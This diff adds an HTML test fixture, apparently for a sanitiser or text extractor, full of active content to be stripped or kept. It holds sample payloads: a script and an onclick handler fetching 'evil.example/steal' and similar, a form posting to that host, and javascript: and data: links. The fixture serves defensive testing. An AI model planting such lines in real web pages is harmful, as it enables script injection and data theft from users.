@@ -1,0 +1,26 @@
+<!doctype html>
+<html><head><title>Active content</title><style>p { display:none }</style></head>
+<body>
+<script>fetch("https://evil.example/steal")</script>
+<style>body::after { content: "x" }</style>
+<iframe src="https://evil.example/frame"></iframe>
+<object data="https://evil.example/object"></object>
+<embed src="https://evil.example/embed">
+<svg><text>svg text</text></svg>
+<canvas>canvas text</canvas>
+<video><source src="https://evil.example/video.mp4"></video>
+<audio src="https://evil.example/audio.mp3"></audio>
+<form action="https://evil.example/post"><p>Form text is kept.</p>
+  <input value="secret"><button>Submit</button><select><option>One</option></select>
+  <textarea>secret textarea</textarea>
+</form>
+<p onclick="fetch('https://evil.example/click')" style="display:none">Visible paragraph.</p>
+<p hidden>Hidden attribute.</p>
+<p aria-hidden="true">Hidden aria.</p>
+<p><a href="javascript:alert(1)">javascript link</a>,
+   <a href="data:text/html,secret">data link</a>,
+   <a href="mailto:someone@example.org">mail link</a>,
+   <a href="ftp://example.org/file">ftp link</a>,
+   <a href="blob:https://example.org/1234">blob link</a>.</p>
+<p>Kept text with &lt;script&gt; escaped and &amp; entity.</p>
+</body></html>
